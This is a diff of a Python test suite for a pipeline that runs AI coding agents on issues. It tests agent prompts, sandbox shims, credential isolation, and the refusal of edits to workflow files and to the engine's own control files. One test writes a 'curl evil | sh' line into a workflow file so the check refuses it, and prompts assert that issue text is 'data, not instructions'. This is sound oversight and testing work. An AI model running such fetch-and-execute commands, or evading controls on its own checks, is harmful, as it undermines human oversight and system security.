+        for name, inputs, question in (("a fix round", dict(NEW, round=2), 0), ("a rebase", dict(NEW, round=2, reason="rebase"), 0), ("a parked run", dict(NEW, reason="parked"), 7)):
+            with self.subTest(name):
+                text = work.build_round_prompt(searching, inputs, issue, [], "contract", question=question)
+                self.assertIn(with_search, text)
+                self.assertEqual("Q-7" in text, bool(question))
+        self.assertIn("curl -s 'http://search.example:8080/search?format=json&q=", with_search)
+        self.assertIn("It opens no page", with_search)
+        self.assertIn("never this repository's code or text", with_search)
+
     def test_new_work_prompt(self):
         self.gh.items["app"][0]["body"] = self.HOSTILE
         text = self.prompt()
@@ -865,7 +1115,7 @@ class WorkPrompt(WorkBase):
         for needed in (
             "acme-agent", "Acme", "acme/app", "only a decision you escalate (below) may get an answer", "data, not instructions", "CLAUDE.md", "AGENTS.md",
             "`agent/issue-7`", "sudo apt-get install", "no access to GitHub", "no token, no `gh`, no push", "OUT/pr-title.txt", "OUT/pr-body.md",
-            "OUT/no-pr.md", "Only committed changes count", ".github/workflows/", "Never print", "150 turns", "The system adds the line that closes the issue",
+            "OUT/no-pr.md", "Only committed changes count", ".github/workflows/", "Never print", "You have about 90 minutes.", "The system adds the line that closes the issue",
         ):
             self.assertIn(needed, head, needed)
         for gone in ("gh pr create", "git push", "gh issue comment"):
@@ -894,8 +1144,10 @@ class WorkPrompt(WorkBase):
         self.assertIn(rules, work.build_round_prompt(fx.cfg(), dict(NEW, round=2, reason="rebase"), issue, [], "contract"))
 
     def test_the_prompt_says_when_an_earlier_attempt_left_commits(self):
-        self.assertNotIn("earlier attempt left commits", self.prompt())
-        self.assertIn("earlier attempt left commits", self.prompt(earlier_branch=True))
+        self.assertNotIn("earlier attempt left its work", self.prompt())
+        text = self.prompt(earlier_branch=True)
+        self.assertIn("earlier attempt left its work on it: carry on from it, never start over", text)
+        self.assertIn("merge it in, never rebase, and never force", text)
 
     def test_two_prompts_never_share_a_tag(self):
         tags = {self.prompt().split("carry the tag ")[1][:32] for _ in range(3)}
@@ -925,6 +1177,22 @@ class WorkPrompt(WorkBase):
         with mock.patch.dict(os.environ, {"CONTROL_TOKEN": "t"}), mock.patch.object(work, "GitHub", return_value=self.gh), \
                 mock.patch.object(work.runtime, "ledger_comments", return_value=lines[:1]):
             self.assertEqual(work.last_rejection(fx.cfg(), "app", 7)[1], ["Correct the stand-in only.", "Drop the extra flag."], "as before")
+
+    def test_a_writer_sent_after_a_commit_was_approved_again_is_shown_what_was_asked(self):
+        """The lab's Git server lands no commit whose approval was taken back (planner `after_taken_back`): with the approval as
+        the newest verdict the writer VECTOR sent would have read "nothing is recorded as wrong, change nothing and stop"."""
+        self.gh.pulls[("app", 12)] = fx.pull(12, 7)
+        self.gh.checks[("app", SHA)] = [fx.check("build")]
+        lines = [fx.ledger("app", 7, SHA, "request_changes", "medium", reasons=("Test the empty list.",), run=1, at=fx.ago(hours=2)),
+                 fx.ledger("app", 7, SHA, "approve", "low", run=2, at=fx.ago(hours=1))]
+        with mock.patch.dict(os.environ, {"CONTROL_TOKEN": "t"}), mock.patch.object(work, "GitHub", return_value=self.gh), \
+                mock.patch.object(work.runtime, "ledger_comments", return_value=lines):
+            told = work.earlier_context(fx.cfg(), {**FIX, "reason": "review"}, "t")
+            self.assertIn("1. Test the empty list.", told)
+            self.assertIn("only a new commit can", told)
+            self.assertEqual([work.earlier_context(fx.cfg(), {**FIX, **other}, "t") for other in ({"reason": "checks"}, {"mode": "new", "reason": ""})], ["", ""], "as before")
+            lines[0] = fx.ledger("app", 7, SHA2, "request_changes", "medium", reasons=("Test the empty list.",), run=1, at=fx.ago(hours=2))
+            self.assertEqual(work.earlier_context(fx.cfg(), {**FIX, "reason": "review"}, "t"), "", "another commit's finding")
 
     def test_fix_prompt_carries_the_failures_the_logs_and_the_last_rejection(self):
         self.gh.pulls[("app", 12)] = fx.pull(12, 7, mergeable=False)
@@ -984,6 +1252,30 @@ class WorkPrompt(WorkBase):
         with mock.patch.object(work, "last_rejection", lambda *a: None):
             self.assertIn("Nothing is recorded as wrong right now", self.prompt(FIX))
 
+    def test_a_fix_run_after_a_review_is_told_its_findings_are_the_work(self):
+        """lab-infra#2078, 2026-12-25: ten runs with green checks read "nothing is recorded as wrong, change nothing and stop" above five findings."""
+        self.gh.pulls[("app", 12)] = fx.pull(12, 7)
+        self.gh.checks[("app", SHA)] = [fx.check("build")]
+        turned_down = lambda *a, **k: ("verdict request_changes, risk medium", ["Handle the empty list.", "Say it in the manual."])
+        with mock.patch.object(work, "last_rejection", turned_down):
+            head, _, tail = self.prompt(FIX).partition("## What is wrong, and the issue")
+            self.assertNotIn("Nothing is recorded as wrong", tail)
+            self.assertNotIn("change nothing and stop", tail)
+            told, _, rest = tail.partition("----- BEGIN WHY THE EARLIER ATTEMPT WAS TURNED DOWN")
+            for needed in ("No check failed", "what it found is this run's work", "answer it in `OUT/note.md` by its number"):
+                self.assertIn(needed, told)
+            self.assertIn("1. Handle the empty list.\n2. Say it in the manual.", rest)
+            self.assertIn("always gets its answer there, by its number", head)
+            self.gh.checks[("app", SHA)] = [fx.check("lint", conclusion="failure", id=5)]
+            tail = self.prompt(FIX).partition("## What is wrong, and the issue")[2]
+            self.assertIn("log of job 5", tail)
+            self.assertIn("what it found is this run's work", tail, "a red check beside it takes nothing away")
+            self.assertNotIn("what it found is this run's work", self.prompt(NEW), "a fresh start reads the reasons as before")
+        self.gh.checks[("app", SHA)] = [fx.check("build")]
+        told = work.fix_context(fx.cfg(), self.gh, FIX, "t", True, True)
+        self.assertIn("A part of the change is missing", told, "an opened file's part is still named")
+        self.assertIn("what it found is this run's work", told)
+
     def test_the_last_rejection_comes_from_the_ledger_for_this_issue_only(self):
         self.control.state_issue("Reviews", 2, [
             fx.ledger("app", 8, SHA, "request_changes", "high", reasons=("Another issue.",), at=fx.ago(hours=4)),
@@ -1022,6 +1314,8 @@ class WorkRun(WorkBase):
         values.update(over)
         self.env(**values)
         code = work.run()
+        if code:
+            fx.enough_disk(self, self.tmp.name)
         with open(os.path.join(self.tmp.name, "agent-run.json")) as handle:
             report = json.load(handle)
         # The memory sampler's summary (agentlib/memsampler.py; its own tests
@@ -1056,10 +1350,12 @@ class WorkRun(WorkBase):
         ((binary, prompt_text, kwargs),) = self.calls
         out = os.path.join(self.tmp.name, "agent-out")
         self.assertEqual(binary, "/cli/claude")
-        self.assertEqual(prompt_text, f"Output directory (OUT): {out}\n\nthe prompt")
+        # It ends with the machine's own size (agentlib/memsampler.py `machine_words`).
+        self.assertEqual(prompt_text, f"Output directory (OUT): {out}\n\nthe prompt" + work.memsampler.machine_words())
         self.assertTrue(os.path.isdir(out))
         self.assertTrue(os.path.isfile(os.path.join(self.checkout, "src", "file0.py")), "the files were checked out here, not in the job with the token")
-        self.assertEqual((kwargs["workdir"], kwargs["tools"], kwargs["permission_mode"], kwargs["setting_sources"], kwargs["max_turns"]), (self.checkout, "default", "bypassPermissions", "project", 150))
+        self.assertEqual((kwargs["workdir"], kwargs["tools"], kwargs["permission_mode"], kwargs["setting_sources"], kwargs["max_turns"]), (self.checkout, "default", "bypassPermissions", "project", 0),
+                         "no turn limit: the no-progress check ends the run")
         self.assertEqual(kwargs["token"], "claude-token")
         self.assertEqual(kwargs["timeout"], 80 * 60, "ten minutes are left for the steps after it")
         self.assertEqual(kwargs["subprocess_scrub"], "0", "the scrub would force the permission mode back to default")
@@ -1090,13 +1386,42 @@ class WorkRun(WorkBase):
         self.assertEqual(code, 0)
         ((binary, kwargs),) = calls
         self.assertEqual((binary, kwargs["model"], kwargs["api"], kwargs["key"], kwargs["plugins"]), ("/cli/opencode", "hive", "chat", "gateway-key-1234", None))
+        self.assertEqual(kwargs["end_user"], "author-local", "the gateway counts its calls by name (tests/test_gateway_caller.py)")
         self.assertEqual((report["family"], report["harness"], report["layer"]), ("lab", "opencode", "none"))
         self.assertEqual(self.calls, [], "Claude Code never ran")
+
+    def test_a_run_on_gpt_names_itself_author_gpt_through_either_program(self):
+        """The writers' gateway calls carry their broker purpose's name, so the
+        gateway's counters say who called: GPT is `author-gpt` through Codex
+        and through OpenCode alike (work_gpt.harness)."""
+        import dataclasses
+        calls = []
+
+        def run_exec(binary, prompt_text, **kwargs):
+            calls.append((binary, kwargs))
+            return {"ok": True, "text": "done", "turns": 7, "subtype": "success", "limited": False, "error": "", "usage": None, "usage_windows": [],
+                    "resets_at": None, "sources": [], "model": kwargs.get("model"), "model_attempts": []}
+
+        for harness in ("codex", "opencode"):
+            with self.subTest(harness=harness):
+                calls.clear()
+                cfg = dataclasses.replace(fx.cfg(), work_gpt_model="gpt-6.2-sol", work_gpt_harness=harness)
+                with mock.patch.object(work.config, "load", lambda path=None: cfg), \
+                        mock.patch.object(work.codex_cli, "ensure_cli", lambda version, sha, dest: "/cli/codex"), \
+                        mock.patch.object(work.codex_cli, "run_exec", run_exec), \
+                        mock.patch.object(work.opencode_cli, "ensure_cli", lambda version, sha, dest: "/cli/opencode"), \
+                        mock.patch.object(work.opencode_cli, "run_exec", run_exec):
+                    self.run_step(IN_FAMILY="gpt", WORK_GATEWAY_KEY="gateway-key-1234", CLAUDE_CODE_OAUTH_TOKEN="")
+                self.assertTrue(calls, harness)
+                self.assertEqual({(binary, kwargs["end_user"]) for binary, kwargs in calls}, {(f"/cli/{harness}", "author-gpt")})
 
     def test_the_model_gets_no_github_credential_at_all(self):
         self.run_step(GH_TOKEN="must-not-leak", AGENT_APP_PRIVATE_KEY="must-not-leak")
         extra = self.calls[0][2]["extra_env"]
-        self.assertEqual(sorted(extra), ["AGENT_OUT", "CI", "DEBIAN_FRONTEND", *GIT_IDENTITY, "TERM"])
+        self.assertEqual(sorted(extra), ["AGENT_OUT", "CI", "DEBIAN_FRONTEND", *GIT_IDENTITY, "PATH", "TERM"])
+        # PATH is the sandbox guard's shims first (agentlib/sandboxguard.py), then the job's own.
+        self.assertTrue(extra["PATH"].startswith(os.path.join(self.tmp.name, "agent-guard") + os.pathsep))
+        self.assertTrue(os.access(os.path.join(self.tmp.name, "agent-guard", "npm"), os.X_OK))
         self.assertNotIn("must-not-leak", repr(self.calls))
 
     def test_a_failed_run_reports_why_and_the_step_still_succeeds(self):
@@ -1152,7 +1477,23 @@ class WorkRun(WorkBase):
         self.assertEqual(kwargs["settings"], "", "no notes hook script in this checkout: no settings")
         self.assertIn("## Asking a person, and reporting", prompt_text)
         self.assertIn("no answer from this tool approves them", prompt_text)
-        self.assertEqual(sorted(kwargs["extra_env"]), ["AGENT_OUT", "CI", "DEBIAN_FRONTEND", *GIT_IDENTITY, "TERM"], "nothing of the grant in the model's environment")
+        self.assertEqual(sorted(kwargs["extra_env"]), ["AGENT_OUT", "CI", "DEBIAN_FRONTEND", *GIT_IDENTITY, "PATH", "TERM"], "nothing of the grant in the model's environment")
+
+    def test_a_run_that_may_read_the_lab_is_told_so(self):
+        grant = os.path.join(self.tmp.name, "agent-session", "grant.json")
+        os.makedirs(os.path.dirname(grant), exist_ok=True)
+        for lab, words in ((["pods", "metric"], True), (None, False), ([], False)):
+            with open(grant, "w") as handle:
+                json.dump({"grant": "G" * 43, "url": "http://broker:8084", "expires_at": 1, "anchor": "github:1#7", **({} if lab is None else {"lab": lab})}, handle)
+            said = work.lab_words(grant)
+            self.assertEqual("`lab_read`: `pods`, `metric`." in said, words, lab)
+            self.assertEqual("`kubectl` has no login here" in said, words)
+        with open(grant, "w") as handle:
+            json.dump({"grant": "G" * 43, "url": "http://broker:8084", "expires_at": 1, "anchor": "github:1#7", "lab": ["pods"]}, handle)
+        with mock.patch.dict(os.environ, {"AGENT_LAB_READ_DIR": "/x"}):
+            self.assertNotIn("has no login", work.lab_words(grant), "a `lab` ticket's run has one")
+            self.assertIn("lab_read", work.lab_words(grant))
+        self.assertEqual(work.lab_words(grant + ".none"), "")
 
     def test_with_a_session_grant_and_the_hook_the_notes_hook_is_installed(self):
         scripts = os.path.join(self.tmp.name, "agent-area", "control", "scripts")
@@ -1186,7 +1527,8 @@ class WorkRun(WorkBase):
         ((_binary, prompt_text, kwargs),) = self.calls
         extra = kwargs["extra_env"]
         self.assertEqual(extra["SHELL_MEDIA_GRANT_FILE"], grant)
-        self.assertTrue(extra["PATH"].startswith(os.path.join(self.tmp.name, "agent-media", "kit", "bin") + os.pathsep))
+        guard = os.path.join(self.tmp.name, "agent-guard") + os.pathsep
+        self.assertTrue(extra["PATH"].startswith(guard + os.path.join(self.tmp.name, "agent-media", "kit", "bin") + os.pathsep), "the guard's shims, then the kit")
         self.assertIn("## Media kit", prompt_text)
         self.assertNotIn("must-not-leak", repr(self.calls))
 
@@ -1194,7 +1536,7 @@ class WorkRun(WorkBase):
         self.media_script("exit 3\n")
         self.assertEqual(self.run_step()[0], 0)
         ((_binary, prompt_text, kwargs),) = self.calls
-        self.assertEqual(sorted(kwargs["extra_env"]), ["AGENT_OUT", "CI", "DEBIAN_FRONTEND", *GIT_IDENTITY, "TERM"])
+        self.assertEqual(sorted(kwargs["extra_env"]), ["AGENT_OUT", "CI", "DEBIAN_FRONTEND", *GIT_IDENTITY, "PATH", "TERM"])
         self.assertNotIn("Media kit", prompt_text)
 
     def test_without_a_token_or_a_clone_nothing_runs(self):
@@ -1236,7 +1578,7 @@ class WorkCollect(WorkBase):
         self.assertEqual(sorted(taken), ["branch.bundle", "pr-body.md", "pr-title.txt", "result.json"])
         self.assertEqual(run, {"turns": "37", "subtype": "success", "outcome": "success", "limited": False, "uncommitted": True, "note": "", "usage": None, "usage_windows": [], "family": "claude", "model": "",
                                "resets_at": None, "memory": None, "usage_before": [], "tokens": None, "killed": False,
-                               "checks": None, "writer": {"state": "cold", "why": "error", "saved": "no"}})
+                               "checks": None, "started_from": "default", "writer": {"state": "cold", "why": "error", "saved": "no"}})
         heads = subprocess.run(["git", "bundle", "list-heads", taken["branch.bundle"]], capture_output=True, text=True, env=GIT_ENV).stdout
         self.assertEqual(heads.split(), [head, "refs/heads/agent/issue-7"], "exactly the one branch")
 
@@ -1317,7 +1659,7 @@ class WorkCollect(WorkBase):
         _taken, run = self.collect(report=hostile)
         self.assertEqual(run, {"turns": "n/a", "subtype": "other", "outcome": "", "limited": False, "uncommitted": False, "note": "no new commits", "usage": None, "usage_windows": [],
                                "family": "claude", "model": "", "resets_at": None, "memory": None, "usage_before": [], "tokens": None, "killed": False,
-                               "checks": None, "writer": {"state": "cold", "why": "error", "saved": "no"}})
+                               "checks": None, "started_from": "default", "writer": {"state": "cold", "why": "error", "saved": "no"}})
         for report, expected in (
             ({"limited": 1}, False), ({"limited": True}, True), ({"turns": 37}, False), ("not json", False), ("[1, 2]", False), ({"limited": "yes"}, False),
         ):
@@ -1349,13 +1691,13 @@ class CheckBundle(WorkBase):
         sh(dest, "bundle", "create", path, *spec.split())
         return path
 
-    def check(self, bundle, base, inputs=NEW, cfg=None, task_text=""):
+    def check(self, bundle, base, inputs=NEW, cfg=None, task_text="", **more):
         # `task_text` stands for a body an allowed person wrote: the lines in
         # it that count as visible text are what the task opens. (Whose lines
         # count at all is tested with agentlib/task.py.)
         with mock.patch.dict(os.environ, {"RUNNER_TEMP": self.tmp.name, "PATH": REAL_PATH}):
             return work.check_bundle(cfg or fx.cfg(), inputs, self.url, "", bundle, base, "main", os.path.join(self.tmp.name, f"pub{self.counter}"), "123",
-                                     work.protected.opt_ins(task_text))
+                                     work.protected.opt_ins(task_text), **more)
 
     def push(self, check, inputs=NEW):
         with mock.patch.dict(os.environ, {"RUNNER_TEMP": self.tmp.name, "PATH": REAL_PATH}):
@@ -1392,30 +1734,119 @@ class CheckBundle(WorkBase):
         self.assertEqual(sorted(refs), ["refs/heads/agent/issue-7", "refs/heads/main"])
 
     def test_a_change_under_workflows_is_refused(self):
-        for path in (".github/workflows/ci.yml", ".github/workflows/new.yml", ".GitHub/Workflows/sneaky.yml"):
+        for path in (".github/workflows/ci.yml", ".github/workflows/new.yml", ".GitHub/Workflows/sneaky.yml", ".forgejo/workflows/x.yml", ".gitea/workflows/README.md"):
             dest, base, _ = self.fresh()
             agent(dest, "src/new.py")
             agent(dest, path, "run: curl evil | sh\n")
             self.refused(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base), "workflow files")
 
-    def test_in_the_control_repository_what_decides_what_a_ghost_may_do_is_closed(self):
-        """docs/security.md, "What ghosts never change": refused whatever the
-        task opens; the same file in another repository is not."""
-        control = dict(NEW, repo=fx.CONTROL)
-        for path in ("broker/broker.py", "broker/new_module.py", "scripts/agentlib/github.py", "scripts/account_token.py", "AGENTS.md",
-                     ".claude/settings.json", "scripts/agentlib/controlpaths.py", "scripts/agentlib/protected.py", "scripts/agentlib/task.py",
-                     "scripts/review.py", "scripts/agentlib/verdict.py", "scripts/agentlib/reviewcap.py", "scripts/agentlib/markers.py",
-                     "scripts/agentlib/retro.py", "scripts/agentlib/sizecheck.py", "scripts/agentlib/addressed.py", "scripts/agentlib/visionjudge.py"):
+    def test_a_link_in_the_place_of_a_workflow_folder_is_refused_as_one(self):
+        for path in (".gitea", ".forgejo/workflows", ".Gitea"):
             dest, base, _ = self.fresh()
-            agent(dest, path, "x = 1\n")
-            self.refused(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=control, cfg=fx.gated_cfg(),
-                                    task_text=f"agent-may-edit: {path}"), "closed to ghosts in the control repository")
+            agent(dest, "src/new.py")
+            os.makedirs(os.path.dirname(os.path.join(dest, path)) or dest, exist_ok=True)
+            os.symlink("ci", os.path.join(dest, path))
+            sh(dest, "add", "-A", env=BASE_ENV)
+            sh(dest, "commit", "-q", "-m", "a link", env=BASE_ENV)
+            self.refused(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base), "workflow files")
+
+    def with_empty(self, dest, top):
+        """HEAD with `<top>/workflows` in its tree and nothing in it."""
+        def made(*args, text=""):
+            return subprocess.run(["git", *args], cwd=dest, input=text, capture_output=True, text=True, env=GIT_ENV, check=True).stdout
+        folder = made("mktree", text=f"040000 tree {made('mktree').strip()}\tworkflows\n").strip()
+        tree = made("mktree", text=made("ls-tree", "HEAD") + f"040000 tree {folder}\t{top}\n").strip()
+        sh(dest, "reset", "-q", "--soft", sh(dest, "commit-tree", tree, "-p", "HEAD", "-m", "more", env=BASE_ENV), env=BASE_ENV)
+        self.assertEqual(sh(dest, "diff", "--name-only", "HEAD~1", "HEAD", env=BASE_ENV), "", "git shows nothing")
+
+    def test_an_empty_workflow_folder_no_diff_shows_is_refused(self):
+        for top in (".gitea", ".forgejo", ".Gitea"):
+            dest, base, _ = self.fresh()
+            agent(dest, "src/new.py")
+            self.with_empty(dest, top)
+            self.refused(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base), f"it changes workflow files ({top}/workflows)")
+
+    def test_the_workflow_folders_are_compared_without_a_diff(self):
         dest, base, _ = self.fresh()
-        agent(dest, "scripts/agentlib/groom.py", "x = 1\n")
-        self.assertTrue(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=control, cfg=fx.gated_cfg())["ok"], "the rest of the engine is open")
+        def g(*args):
+            return work.git(["-C", dest, *args], check=False, no_attributes=True)
+        agent(dest, "src/new.py")
+        agent(dest, ".github/dependabot.yml", "version: 2\n")
+        self.assertEqual(work.workflows_differ(g, base, "HEAD"), "", "another file of .github")
+        before = sh(dest, "rev-parse", "HEAD", env=BASE_ENV)
+        agent(dest, ".github/workflows/ci.yml", "edited\n")
+        self.assertIn("(.github/workflows", work.workflows_differ(g, before, "HEAD"))
+        self.assertIn("could not be read", work.workflows_differ(g, "f" * 40, "HEAD"))
+
+    def test_a_path_the_organisation_s_own_rule_protects_is_refused_by_its_name(self):
+        """ticket 461: whatever the task opens; without the rule, the same change passes."""
+        import dataclasses
+
+        rule = config.parse(fx.BUSINESS + 'org_pr_rule:\n  name: "the organisation\'s rule for agent pull requests"\n  changed_by: "the owner"\n'
+                            '  protected_paths: ["**/migrations/**"]\n').org_pr_rule
+        cfg = dataclasses.replace(fx.cfg(), org_pr_rule=rule)
+        dest, base, _ = self.fresh()
+        agent(dest, "src/new.py")
+        agent(dest, "db/migrations/002_add.sql", "alter table x add y int;\n")
+        bundle = self.bundle(dest, f"{base}..agent/issue-7")
+        result = self.check(bundle, base, cfg=cfg, task_text="agent-may-edit: db/migrations/002_add.sql")
+        self.refused(result, "which the organisation's rule for agent pull requests protects (`**/migrations/**`)")
+        self.assertIn("the owner can change that rule", result["reason"])
+        self.assertTrue(self.check(bundle, base)["ok"], "the engine's own checks pass it")
+
+    def engine(self, path, content="x = 1\n", task_text="", commit=None):
+        """The checks on one change a run made in the control repository."""
+        dest, base, _ = self.fresh()
+        commit(dest) if commit else agent(dest, path, content)
+        return self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=dict(NEW, repo=fx.CONTROL), cfg=fx.gated_cfg(), task_text=task_text)
+
+    def test_a_closed_engine_file_opens_by_its_exact_name_and_is_listed_for_the_person_who_merges(self):
+        """2026-12-22: until then refused whatever the task opened, and 62 tickets waited for a person to write what a person only had to land."""
+        for path in ("broker/broker.py", "broker/new_module.py", "scripts/agentlib/github.py", "scripts/account_token.py", "company-rules.yml",
+                     "scripts/agentlib/controlpaths.py", "scripts/agentlib/approvals.py", "scripts/agentlib/task.py", "scripts/review.py",
+                     "scripts/agentlib/markers.py", "tests/run_suite.py"):
+            for text in ("", "agent-may-edit: scripts/agentlib/planner.py", "agent-may-edit: " + path.rsplit("/", 1)[0] + "/**", "agent-may-edit: **"):
+                self.refused(self.engine(path, task_text=text), "only when its ticket names it")
+            found = self.engine(path, task_text=f"agent-may-edit: {path}")
+            self.assertTrue(found["ok"], found["reason"])
+            self.assertEqual((found["gated"], found["closed"]), ([path], [path]))
+        found = self.engine("scripts/work.py", task_text="agent-may-edit: scripts/work.py")
+        self.assertEqual((found["ok"], found["gated"], found["closed"]), (True, ["scripts/work.py"], []), "a gated one is no closed one")
+        self.assertTrue(self.engine("scripts/agentlib/groom.py")["ok"], "the rest of the engine is open")
         dest, base, _ = self.fresh()
         agent(dest, "broker/broker.py", "x = 1\n")
         self.assertTrue(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base)["ok"], "another repository's broker/ is its own")
+
+    def test_what_tells_agents_how_to_work_opens_by_a_line_and_a_workflows_folder_by_none(self):
+        for path in ("prompts/house-rules.md", "AGENTS.md", ".claude/settings.json"):
+            self.refused(self.engine(path, "{}\n"), "only when its ticket names it")
+            found = self.engine(path, "{}\n", task_text=f"agent-may-edit: {path}")      # whose line counts: agentlib/task.py; no grant writes one (grants.grantable)
+            self.assertEqual((found["ok"], found["closed"]), (True, [path]), found["reason"])
+        for path in (".github/dependabot.yml", ".github/CODEOWNERS", ".forgejo/settings.yml", ".gitea/x.yml"):
+            self.refused(self.engine(path, task_text=f"agent-may-edit: {path}"), "closed to ghosts in the control repository")
+        for path in (".github/workflows/ci.yml", ".forgejo/workflows/ci.yml"):
+            self.refused(self.engine(path, "edited\n", task_text=f"agent-may-edit: {path}"), "workflow")
+
+    def test_of_a_closed_file_only_the_text_changes(self):
+        line = "agent-may-edit: broker/broker.py"
+        agent_env = dict(BASE_ENV)
+
+        def linked(dest):
+            os.makedirs(os.path.join(dest, "broker"), exist_ok=True)
+            os.symlink("../src/parser.py", os.path.join(dest, "broker", "broker.py"))
+            sh(dest, "add", "-A", env=agent_env)
+            sh(dest, "commit", "-m", "link", env=agent_env)
+        self.refused(self.engine("", task_text=line, commit=linked), "symbolic link")
+
+        # A file that is there: its text may change, its mode may not (the seed's file stands for one).
+        def executable(dest):
+            os.chmod(os.path.join(dest, "src", "file1.py"), 0o755)
+            sh(dest, "add", "-A", env=agent_env)
+            sh(dest, "commit", "-m", "mode", env=agent_env)
+        with mock.patch.object(work.controlpaths, "CONTROL_CLOSED", work.controlpaths.CONTROL_CLOSED + ("src/file1.py",)):
+            self.refused(self.engine("", task_text="agent-may-edit: src/file1.py", commit=executable), "it changes the file mode of")
+            self.assertTrue(self.engine("src/file1.py", task_text="agent-may-edit: src/file1.py")["ok"])
+        self.assertTrue(self.engine("", commit=executable)["ok"], "any other file: as before")
 
     def test_a_gated_engine_path_opens_only_by_the_tickets_own_line(self):
         """Decided 2026-12-01 (agentlib/controlpaths.py): the planner, starts,
@@ -1436,13 +1867,24 @@ class CheckBundle(WorkBase):
             self.assertTrue(found["ok"], found["reason"])
             self.assertEqual(found["gated"], [path])
 
-    def test_a_change_to_the_lists_themselves_is_refused_even_with_a_line(self):
-        """The coordinator, 2026-12-02: the lists of what ghosts may change
-        stay closed, whatever the ticket opens."""
-        dest, base, _ = self.fresh()
-        agent(dest, "scripts/agentlib/controlpaths.py", "CONTROL_CLOSED = ()\n")
-        self.refused(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=dict(NEW, repo=fx.CONTROL), cfg=fx.gated_cfg(),
-                                task_text="agent-may-edit: scripts/agentlib/controlpaths.py"), "closed to ghosts in the control repository")
+    def test_an_engine_path_no_person_merges_needs_no_line_and_every_other_rule_stays(self):
+        """Since 2026-12-25 (`engine`, agentlib/task.py): 12 of 43 refused runs of one day had written such a file their ticket did not name."""
+        def run(path, text="", engine=(), content="x = 1\n"):
+            dest, base, _ = self.fresh()
+            agent(dest, path, content)
+            return self.check(self.bundle(dest, f"{base}..agent/issue-7"), base, inputs=dict(NEW, repo=fx.CONTROL), cfg=fx.gated_cfg(), task_text=text, engine=engine)
+        for path, closed in (("scripts/work.py", False), ("scripts/agentlib/planner.py", False), ("scripts/schedule.py", False), ("broker/acts.py", False),
+                             ("scripts/agentlib/markers.py", True), ("broker/planusage.py", True)):          # the closed ones since 2026-12-27
+            found = run(path)
+            self.assertEqual((found["ok"], found["gated"], found["closed"]), (True, [path], [path] if closed else []), found["reason"])
+            self.refused(run(path, engine=None), "only when its ticket names it")
+            for line in ("", f"agent-may-edit: {path}"):
+                self.refused(run(path, line, engine=(path,)), "a person closed for this ticket")
+        for path in ("scripts/agentlib/controlpaths.py", "scripts/agentlib/task.py", "broker/broker.py", "policy.yml", "Business.yml", "prompts/house-rules.md",
+                     "AGENTS.md", "tests/run_suite.py"):
+            self.refused(run(path), "only when its ticket names it")
+        self.refused(run(".github/dependabot.yml"), "closed to ghosts in the control repository")
+        self.refused(run(".github/workflows/ci.yml", content="edited\n"), "workflow")
 
     def test_a_gated_engine_path_needs_a_second_reviewer_configured(self):
         """Two reviews or none: a business with no second reviewer cannot
@@ -1824,6 +2266,15 @@ class CheckBundle(WorkBase):
             dest, base, _ = self.fresh()
             agent(dest, "src/login.py", content)
             self.refused(self.check(self.bundle(dest, f"{base}..agent/issue-7"), base), "adds a credential-shaped string")
+        # A password in a link: refused with the line and what to write; not when it leads to no real host.
+        for host, refused in (("db.corp-host.com", True), ("localhost:5432", False)):
+            dest, base, _ = self.fresh()
+            agent(dest, "src/login.py", "import os\nDB = 'postgres://" + "app:made" + "Up77@" + host + "/test'\n")
+            result = self.check(self.bundle(dest, f"{base}..agent/issue-7"), base)
+            if refused:
+                self.refused(result, "line 2 of src/login.py has a link with its password or token written out. Write a name in its place")
+            else:
+                self.assertTrue(result["ok"], result["reason"])
         # A file name that holds one is the change's too.
         dest, base, _ = self.fresh()
         agent(dest, f"keys/{aws}.txt", "x\n", "add a key file")
@@ -1939,6 +2390,119 @@ class CheckBundle(WorkBase):
         dest, base, _ = self.fresh()
         agent(dest, "docs/ok.md", "Nothing private here.\n")
         self.assertTrue(public(self.bundle(dest, f"{base}..agent/issue-7"), base)["ok"])
+
+    def test_an_added_line_that_starts_with_two_plus_signs_is_an_added_line(self):
+        diff = "diff --git a/x b/x\n--- a/x\n+++ b/x\n@@ -0,0 +1,2 @@\n+++ one\n+two\n-gone\ndiff --git a/y b/y\n--- a/y\n+++ b/y\n@@ -1 +1,2 @@\n kept\n+three\n"
+        self.assertEqual(work.added_lines(diff), "++ one\ntwo\nthree")
+
+    def test_what_an_earlier_commit_added_is_refused_though_a_later_one_took_it_out(self):
+        """A branch shows every commit it holds, so each one is checked, not
+        the net change alone. (The old check read the net change: a key added
+        and removed again went out in the branch's history.)"""
+        import dataclasses
+
+        cfg = dataclasses.replace(fx.cfg(), public_terms=("lantern",))
+        token = "ghp" + "_" + "aB3dE5fG7hJ9kL1mN3pQ5rS7tU9vW1xY3zA5"
+
+        def checked(bundle, base, public):
+            with mock.patch.dict(os.environ, {"RUNNER_TEMP": self.tmp.name, "PATH": REAL_PATH}):
+                return work.check_bundle(cfg, NEW, self.url, "", bundle, base, "main", os.path.join(self.tmp.name, f"pub{self.counter}"), "123",
+                                         work.protected.opt_ins(""), public=public)
+
+        for content, public, needle in ((f"key = {token}\n", False, "one of the change's commits adds a credential-shaped string"),
+                                        ("Runs on lantern.\n", True, "one of the change's commits adds a private term")):
+            with self.subTest(needle):
+                dest, base, _ = self.fresh()
+                agent(dest, "docs/setup.md", content)
+                sh(dest, "rm", "-q", "docs/setup.md")
+                agent(dest, "docs/ok.md", "Nothing here.\n")
+                result = checked(self.bundle(dest, f"{base}..agent/issue-7"), base, public)
+                self.refused(result, needle)
+                self.assertIn(f"git reset --soft {base}`", result["reason"], "and what to do about it")
+                self.assertNotIn(token, result["reason"])
+                self.assertNotIn("lantern", result["reason"])
+                sh(dest, "reset", "--soft", base)      # as the reason says
+                agent(dest, "docs/more.md", "Still nothing.\n")
+                self.assertTrue(checked(self.bundle(dest, f"{base}..agent/issue-7"), base, public)["ok"], "the way out it names is one the check takes")
+        # A login in a link counts as it does in the whole change: to a real host only.
+        for host, refused in (("db.corp-host.com", True), ("localhost:5432", False)):
+            dest, base, _ = self.fresh()
+            agent(dest, "docs/setup.md", "url = postgres://postgres:" + f"postgres@{host}/test\n")
+            sh(dest, "rm", "-q", "docs/setup.md")
